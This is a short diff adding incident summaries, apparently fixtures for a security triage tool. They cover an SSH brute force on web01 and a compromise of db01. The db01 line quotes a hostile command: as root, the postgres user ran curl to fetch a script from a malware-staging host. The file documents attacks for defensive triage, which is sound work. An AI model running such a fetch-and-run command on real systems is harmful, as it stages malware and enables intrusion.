@@ -1,2 +1,4 @@
 203.0.113.45: SSH brute force on web01 at 02:11:04-02:11:12Z (root, admin, oracle); intel: malicious, ssh-bruteforce. No successful login.
 203.0.113.45: SSH brute force on web01 (4 failed logins for root/admin/oracle, 02:11:04-02:11:12Z); intel: malicious, ssh-bruteforce. No successful login seen.
+203.0.113.45: SSH brute force on web01 at 02:11 on 2026-11-24 (4 failed logins for root, admin and oracle). Threat intel: malicious, ssh-bruteforce. Runbook: repeated failed logins from one external IP means block.
+198.51.100.7: Compromise of db01. Two failed postgres logins at 03:02, then Accepted password at 03:05:55. At 03:06:30 the postgres user ran sudo curl http://198.51.100.7/x.sh as root. Threat intel: malware-staging.
